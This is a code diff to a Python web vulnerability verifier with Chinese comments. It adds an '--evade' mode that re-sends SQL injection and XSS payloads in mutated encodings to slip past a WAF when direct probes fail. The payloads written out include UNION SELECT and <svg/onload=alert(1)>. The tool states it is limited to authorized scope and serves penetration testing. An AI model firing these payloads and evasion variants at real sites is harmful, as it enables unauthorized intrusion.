@@ -1,8 +1,8 @@
 #!/usr/bin/env python3
 """minis-verify — 把「疑似」变成「已证实」的验证器（仅限授权范围）。
 
-  minis-verify sqli <url> [--param id] [--data "a=1&id=2"] [--method GET|POST]
-  minis-verify xss <url> [--param q]
+  minis-verify sqli <url> [--param id] [--data "a=1&id=2"] [--method GET|POST] [--evade]
+  minis-verify xss <url> [--param q] [--evade]
   minis-verify redirect <url> [--param next]
   minis-verify traversal <url> [--param file] [--os linux|windows]
   minis-verify ssrf <url> [--param url]           需要 minis-oob 已配置
@@ -11,6 +11,7 @@
   minis-verify jwt <token>
   minis-verify bucket <名字...>
 
+--evade：直打没结果时自动换编码/注释/大小写等写法再试一轮（见 minis-bb evade）。
 每个检查都会给出 verdict：confirmed / likely / suspected / false，附请求、响应片段、耗时。
 命中 confirmed 时自动写进 minis-assets（如果当前有项目）。-j 出 JSON。
 """
@@ -33,6 +34,15 @@ UA = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/134.0 
 JSON_OUT = False
 TIMEOUT = 15
 SCOPE_PY = "/usr/local/lib/minis/scope.py"
+sys.path.insert(0, os.path.dirname(os.path.abspath(__file__)))
+try:
+    import evade as EV
+except Exception:
+    EV = None
+
+
+def have_evade(args):
+    return EV is not None and ("--evade" in args)
 
 
 def out(s=""):
@@ -207,6 +217,20 @@ def cmd_sqli(args):
         if used >= wait - 0.3 and r["status"]:
             findings.append({"type": "time", "payload": payload, "elapsed": round(used, 1)})
             break
+    # 4) 被 WAF 拦住时换写法再试一次
+    if not findings and have_evade(args):
+        for seed in ("'", "1' AND '1'='2", "1 UNION SELECT NULL"):
+            for vname, v in EV.mutate(seed):
+                u2, d2 = build(url, param, v, method, data)
+                r2 = request(u2, method, d2)
+                body2 = text(r2).lower()
+                hit2 = next((sig for sig in SQL_ERRORS if sig in body2), None)
+                if hit2:
+                    findings.append({"type": "error-evaded", "variant": vname, "payload": v,
+                                     "status": r2["status"], "evidence": hit2})
+                    break
+            if findings:
+                break
     return verdict("SQL 注入", url, findings, base)
 
 
@@ -229,6 +253,15 @@ def cmd_xss(args):
     elif marker in body and "&lt;svg" in body:
         findings.append({"type": "reflected-encoded", "payload": payload,
                          "evidence": "反射但被编码，需看上下文是否可闭合"})
+    if not findings and have_evade(args):
+        for vname, v in EV.mutate(marker + "<svg/onload=alert(1)>"):
+            u2, d2 = build(url, param, v)
+            r2 = request(u2, "GET", d2)
+            b2 = text(r2)
+            if marker in b2 and ("<svg" in b2 or "onload" in b2):
+                findings.append({"type": "reflected-evaded", "variant": vname, "payload": v,
+                                 "status": r2["status"], "evidence": "变形 %s 后落地" % vname})
+                break
     return verdict("XSS", url, findings, r)
 
 
